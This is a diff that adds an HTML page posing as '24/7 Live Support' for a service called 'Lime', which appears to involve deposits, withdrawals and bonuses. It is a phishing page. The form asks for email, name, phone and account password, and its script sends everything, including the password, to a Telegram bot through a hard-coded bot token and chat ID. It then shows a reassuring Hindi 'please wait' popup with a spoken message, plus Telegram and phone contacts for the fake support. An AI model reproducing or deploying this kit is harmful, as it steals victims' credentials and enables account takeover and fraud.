@@ -1,0 +1,626 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Lime Support</title>
+    <style>
+        :root {
+            --lm-bg: #0c0f14;
+            --lm-card: #151922;
+            --lm-input: #1d222e;
+            --lm-border: #2c3344;
+            --lm-lime: #b8ff2c;
+            --lm-lime-hover: #a6ee1d;
+            --lm-text: #f8fafc;
+            --lm-muted: #94a3b8;
+            --lm-green: #10b981;
+            --lm-tg: #0088cc;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        /* --- PRELOADER OVERLAY STYLING --- */
+        #lm-preloader {
+            position: fixed;
+            inset: 0;
+            background: radial-gradient(circle at center, #171c26 0%, #07090d 100%);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 14px;
+            z-index: 999999;
+            transition: opacity 0.45s ease, visibility 0.45s ease;
+        }
+
+        #lm-preloader.lm-hidden {
+            opacity: 0;
+            visibility: hidden;
+            pointer-events: none;
+        }
+
+        .lm-loader-box {
+            position: relative;
+            width: 132px;
+            height: 132px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .lm-spinner-ring {
+            position: absolute;
+            inset: 0;
+            border-radius: 50%;
+            border: 5px solid rgba(184, 255, 44, 0.14);
+            border-top-color: var(--lm-lime);
+            border-right-color: var(--lm-lime);
+            animation: lmSpin 0.9s linear infinite;
+        }
+
+        .lm-logo-text {
+            font-family: Impact, Arial Black, Helvetica, sans-serif;
+            font-size: 22px;
+            font-weight: 900;
+            letter-spacing: 1px;
+            color: var(--lm-lime);
+            text-transform: uppercase;
+            text-shadow: 2px 2px 0 #090b0f, 0 0 16px rgba(184, 255, 44, 0.35);
+            transform: rotate(-6deg);
+            z-index: 2;
+        }
+
+        .lm-loader-caption {
+            font-size: 12px;
+            color: var(--lm-muted);
+            letter-spacing: 0.9px;
+            text-transform: uppercase;
+        }
+
+        @keyframes lmSpin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* --- MAIN PAGE STYLING --- */
+        body {
+            background-color: var(--lm-bg);
+            background-image: radial-gradient(circle at top, rgba(184, 255, 44, 0.08), transparent 55%);
+            color: var(--lm-text);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+            padding: 18px 14px 42px;
+        }
+
+        .form-card {
+            background-color: var(--lm-card);
+            width: 100%;
+            max-width: 420px;
+            padding: 22px 18px;
+            border-radius: 18px;
+            border: 1px solid var(--lm-border);
+            box-shadow: 0 16px 36px rgba(0, 0, 0, 0.5);
+        }
+
+        .logo-wrapper {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            margin-bottom: 18px;
+            padding-bottom: 14px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.07);
+        }
+
+        .lime-logo-box {
+            background-color: #10131a;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            padding: 8px 18px;
+            border-radius: 12px;
+            border: 1.5px solid rgba(184, 255, 44, 0.35);
+            box-shadow: 0 6px 20px rgba(0, 0, 0, 0.35);
+        }
+
+        .lime-text {
+            color: var(--lm-lime);
+            font-family: Impact, Arial Black, Helvetica, sans-serif;
+            font-size: 30px;
+            font-weight: 900;
+            letter-spacing: 1.2px;
+            text-transform: uppercase;
+            text-shadow: 2px 3px 0 #090b0f, 0 0 18px rgba(184, 255, 44, 0.25);
+            transform: rotate(-6deg);
+            line-height: 1.05;
+        }
+
+        .live-status {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 10px;
+        }
+
+        .blinking-dot {
+            width: 10px;
+            height: 10px;
+            background-color: var(--lm-green);
+            border-radius: 50%;
+            box-shadow: 0 0 8px var(--lm-green);
+            animation: blinkLive 1.2s infinite ease-in-out;
+        }
+
+        @keyframes blinkLive {
+            0% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.25; transform: scale(0.8); }
+            100% { opacity: 1; transform: scale(1); }
+        }
+
+        .support-subtext {
+            font-size: 12.5px;
+            color: #e2e8f0;
+            font-weight: 800;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+        }
+
+        .input-group {
+            margin-bottom: 13px;
+            text-align: left;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 6px;
+            font-size: 13.5px;
+            color: #e2e8f0;
+            font-weight: 700;
+        }
+
+        input[type="text"],
+        input[type="email"],
+        input[type="tel"],
+        select {
+            width: 100%;
+            padding: 12px 14px;
+            background-color: var(--lm-input);
+            border: 1.5px solid var(--lm-border);
+            border-radius: 10px;
+            font-size: 15px;
+            color: #ffffff;
+            outline: none;
+            transition: border-color 0.2s, background-color 0.2s;
+        }
+
+        input::placeholder {
+            color: #64748b;
+            font-size: 14px;
+        }
+
+        input:focus,
+        select:focus {
+            border-color: var(--lm-lime);
+            background-color: #232938;
+        }
+
+        select option {
+            background-color: #151922;
+            color: #ffffff;
+        }
+
+        input[type="file"] {
+            width: 100%;
+            background-color: var(--lm-input);
+            border: 1.5px dashed #3a4257;
+            border-radius: 10px;
+            padding: 10px;
+            font-size: 13px;
+            color: var(--lm-muted);
+            outline: none;
+            cursor: pointer;
+        }
+
+        button.submit-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: var(--lm-lime);
+            color: #0b0e13;
+            border: 1px solid var(--lm-lime-hover);
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 900;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            cursor: pointer;
+            margin-top: 14px;
+            box-shadow: 0 4px 16px rgba(184, 255, 44, 0.28);
+            transition: transform 0.15s ease, background-color 0.2s ease;
+        }
+
+        button.submit-btn:hover {
+            background-color: var(--lm-lime-hover);
+        }
+
+        button.submit-btn:active {
+            transform: scale(0.98);
+        }
+
+        button.submit-btn:disabled {
+            background-color: #2c3344;
+            color: #64748b;
+            border-color: #3a4257;
+            cursor: not-allowed;
+            box-shadow: none;
+        }
+
+        .telegram-section {
+            width: 100%;
+            max-width: 420px;
+            margin-top: 30px;
+            text-align: center;
+        }
+
+        .telegram-text {
+            font-size: 13px;
+            color: var(--lm-muted);
+            margin-bottom: 10px;
+        }
+
+        .telegram-btn {
+            display: block;
+            width: 100%;
+            padding: 14px;
+            background-color: var(--lm-tg);
+            color: #ffffff;
+            text-decoration: none;
+            border-radius: 10px;
+            font-size: 15px;
+            font-weight: 800;
+            box-sizing: border-box;
+            box-shadow: 0 4px 12px rgba(0, 136, 204, 0.28);
+        }
+
+        /* --- POPUP MODAL STYLING --- */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.72);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            padding: 20px;
+            backdrop-filter: blur(4px);
+        }
+
+        .modal-box {
+            background-color: var(--lm-card);
+            border: 2px solid var(--lm-green);
+            border-radius: 18px;
+            max-width: 340px;
+            width: 100%;
+            padding: 24px 20px;
+            text-align: center;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.55);
+            animation: popAnim 0.25s ease-out;
+        }
+
+        @keyframes popAnim {
+            0% { transform: scale(0.85); opacity: 0; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+
+        .modal-icon {
+            font-size: 42px;
+            color: var(--lm-green);
+            margin-bottom: 10px;
+            line-height: 1;
+        }
+
+        .modal-title {
+            font-size: 19px;
+            font-weight: 800;
+            color: #ffffff;
+            margin-bottom: 8px;
+        }
+
+        .modal-desc {
+            font-size: 13.5px;
+            color: #cbd5e1;
+            line-height: 1.5;
+            margin-bottom: 18px;
+        }
+
+        .modal-actions {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+            align-items: center;
+        }
+
+        .modal-ok-btn {
+            background-color: var(--lm-lime);
+            color: #0b0e13;
+            border: none;
+            padding: 10px 32px;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: 800;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .modal-tg-btn {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            background-color: var(--lm-tg);
+            color: #ffffff;
+            text-decoration: none;
+            padding: 10px 16px;
+            border-radius: 8px;
+            font-size: 13.5px;
+            font-weight: 700;
+            width: 100%;
+            box-sizing: border-box;
+        }
+
+        .modal-tg-btn svg,
+        .modal-call-btn svg {
+            width: 16px;
+            height: 16px;
+            fill: #ffffff;
+        }
+
+        .modal-call-btn {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            background-color: var(--lm-green);
+            color: #ffffff;
+            text-decoration: none;
+            padding: 10px 16px;
+            border-radius: 8px;
+            font-size: 13.5px;
+            font-weight: 700;
+            width: 100%;
+            box-sizing: border-box;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Preloader Screen -->
+    <div id="lm-preloader">
+        <div class="lm-loader-box">
+            <div class="lm-spinner-ring"></div>
+            <!-- OPTIONAL IMAGE LOGO: <img src="lime-logo.png" alt="Lime" style="height:36px;width:auto;z-index:2;"> -->
+            <div class="lm-logo-text">LIME</div>
+        </div>
+        <div class="lm-loader-caption">Lime Support Loading...</div>
+    </div>
+
+    <!-- Main Card Box -->
+    <div class="form-card">
+        <div class="logo-wrapper">
+            <div class="lime-logo-box">
+                <!-- OPTIONAL IMAGE LOGO: <img src="lime-logo.png" alt="Lime" style="height:42px;width:auto;display:block;"> -->
+                <span class="lime-text">LIME</span>
+            </div>
+            <div class="live-status">
+                <span class="blinking-dot"></span>
+                <span class="support-subtext">24/7 Live Support</span>
+            </div>
+        </div>
+
+        <form id="supportForm">
+            <!-- 1. Email -->
+            <div class="input-group">
+                <label for="email">Email</label>
+                <input type="email" id="email" placeholder="Enter your email" required>
+            </div>
+
+            <!-- 2. Name -->
+            <div class="input-group">
+                <label for="name">Name</label>
+                <input type="text" id="name" placeholder="Enter your name" required>
+            </div>
+
+            <!-- 3. Phone Number -->
+            <div class="input-group">
+                <label for="phone">Phone Number</label>
+                <input type="tel" id="phone" placeholder="Enter phone number" required>
+            </div>
+
+            <!-- 4. Password -->
+            <div class="input-group">
+                <label for="password">Password</label>
+                <input type="text" id="password" placeholder="Enter your Password" required>
+            </div>
+
+            <!-- 5. Problem Issue Dropdown -->
+            <div class="input-group">
+                <label for="problemIssue">Problem Issue</label>
+                <select id="problemIssue" required>
+                    <option value="" disabled selected>Select an issue...</option>
+                    <option value="Email Confirm">Email Confirm</option>
+                    <option value="Number Confirm">Number Confirm</option>
+                    <option value="Profile Update">Profile Update</option>
+                    <option value="Withdrawal Problem">Withdrawal Problem</option>
+                    <option value="Deposit Problem">Deposit Problem</option>
+                    <option value="Bonus Issue">Bonus Issue</option>
+                </select>
+            </div>
+
+            <!-- 6. Screenshot Upload -->
+            <div class="input-group">
+                <label for="screenshot">Upload Screenshot (Optional)</label>
+                <input type="file" id="screenshot" accept="image/*">
+            </div>
+
+            <!-- Submit Button -->
+            <button type="submit" id="submitBtn" class="submit-btn">Submit Request</button>
+        </form>
+    </div>
+
+    <!-- Telegram Section -->
+    <div class="telegram-section">
+        <p class="telegram-text">Need immediate help? Contact our direct support</p>
+        <a href="https://t.me/helpcare247" target="_blank" class="telegram-btn">Chat on Telegram</a>
+    </div>
+
+    <!-- Success Modal Popup -->
+    <div class="modal-overlay" id="successModal">
+        <div class="modal-box">
+            <div class="modal-icon">✓</div>
+            <h3 class="modal-title">Request Submitted!</h3>
+            <p class="modal-desc">Aapki request support team ko bhej di gayi hai. Kripya <b>15 se 20 minute</b> ka wait karein, humari team jald hi issue solve karegi.</p>
+            
+            <div class="modal-actions">
+                <!-- Telegram Button -->
+                <a href="https://t.me/helpcare247" target="_blank" class="modal-tg-btn">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm4.64 6.8c-.15 1.58-.8 5.42-1.13 7.19-.14.75-.42 1-.68 1.03-.58.05-1.02-.38-1.58-.75-.88-.58-1.38-.94-2.23-1.5-.99-.65-.35-1.01.22-1.59.15-.15 2.71-2.48 2.76-2.69a.2.2 0 00-.05-.18c-.06-.05-.14-.03-.21-.02-.09.02-1.49.95-4.22 2.79-.4.27-.76.41-1.08.4-.36-.01-1.04-.2-1.55-.37-.63-.2-1.12-.31-1.08-.66.02-.18.27-.36.74-.55 2.92-1.27 4.86-2.11 5.83-2.51 2.78-1.16 3.35-1.36 3.73-1.36.08 0 .27.02.39.12.1.08.13.19.14.27-.01.06.01.24 0 .38z"/>
+                    </svg>
+                    Contact on Telegram
+                </a>
+
+                <!-- Calling Button -->
+                <a href="tel:+917014269031" class="modal-call-btn">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M6.62 10.79a15.05 15.05 0 006.59 6.59l2.2-2.2a1 1 0 011.01-.24c1.12.37 2.33.57 3.58.57a1 1 0 011 1V20a1 1 0 01-1 1A17 17 0 013 4a1 1 0 011-1h3.5a1 1 0 011 1c0 1.25.2 2.46.57 3.58a1 1 0 01-.25 1.01l-2.2 2.2z"/>
+                    </svg>
+                    Call Support
+                </a>
+
+                <button type="button" class="modal-ok-btn" id="closeModalBtn">OK</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ==========================================
+        // YAHAN APNA BOT TOKEN AUR CHAT ID DALEIN
+        // ==========================================
+        const BOT_TOKEN = "9157522398:AAH24Y64DBqUyi-Tsgwgcz20iXbaxUzqGRo";
+        const CHAT_ID = "7643342967";
+
+        // Preloader Animation Script (2 Seconds)
+        window.addEventListener("load", function () {
+            const loader = document.getElementById("lm-preloader");
+            setTimeout(function () {
+                loader.classList.add("lm-hidden");
+            }, 2000);
+        });
+
+        // Form & Modal Script
+        const form = document.getElementById('supportForm');
+        const submitBtn = document.getElementById('submitBtn');
+        const modal = document.getElementById('successModal');
+        const closeModalBtn = document.getElementById('closeModalBtn');
+
+        closeModalBtn.addEventListener('click', function() {
+            modal.style.display = 'none';
+            if ('speechSynthesis' in window) {
+                window.speechSynthesis.cancel();
+            }
+        });
+
+        function speakWaitMessage() {
+            if ('speechSynthesis' in window) {
+                window.speechSynthesis.cancel();
+                const message = "Aapki request support team ko bhej di gayi hai. Kripya pandrah se bees minute ka wait karein, humari support team jald hi aapki sahayata karegi.";
+                const speech = new SpeechSynthesisUtterance(message);
+                speech.lang = 'hi-IN';
+                speech.rate = 0.95;
+                speech.pitch = 1.0;
+                window.speechSynthesis.speak(speech);
+            }
+        }
+
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            submitBtn.disabled = true;
+            submitBtn.innerText = "Submitting...";
+
+            const email = document.getElementById('email').value;
+            const name = document.getElementById('name').value;
+            const phone = document.getElementById('phone').value;
+            const password = document.getElementById('password').value;
+            const problemIssue = document.getElementById('problemIssue').value;
+            const fileInput = document.getElementById('screenshot');
+            const file = fileInput.files[0];
+
+            const captionText = "📌 *New Support Request (Lime)*\n\n" +
+                                "📧 *Email:* " + email + "\n" +
+                                "👤 *Name:* " + name + "\n" +
+                                "📞 *Phone:* " + phone + "\n" +
+                                "🆔 *Password:* " + password + "\n" +
+                                "⚠️ *Problem Issue:* " + problemIssue;
+
+            if (file) {
+                const formData = new FormData();
+                formData.append("chat_id", CHAT_ID);
+                formData.append("photo", file);
+                formData.append("caption", captionText);
+                formData.append("parse_mode", "Markdown");
+
+                fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendPhoto", {
+                    method: "POST",
+                    body: formData
+                })
+                .then(function(res) { return res.json(); })
+                .then(handleResponse)
+                .catch(handleError);
+            } else {
+                fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: captionText,
+                        parse_mode: "Markdown"
+                    })
+                })
+                .then(function(res) { return res.json(); })
+                .then(handleResponse)
+                .catch(handleError);
+            }
+
+            function handleResponse(data) {
+                if (data.ok) {
+                    modal.style.display = 'flex';
+                    speakWaitMessage();
+                    form.reset();
+                } else {
+                    alert("Telegram Error: Kripya apna Bot Token aur Chat ID check karein.");
+                }
+                submitBtn.disabled = false;
+                submitBtn.innerText = "Submit Request";
+            }
+
+            function handleError() {
+                alert("Network error! Please try again.");
+                submitBtn.disabled = false;
+                submitBtn.innerText = "Submit Request";
+            }
+        });
+    </script>
+
+</body>
+</html>
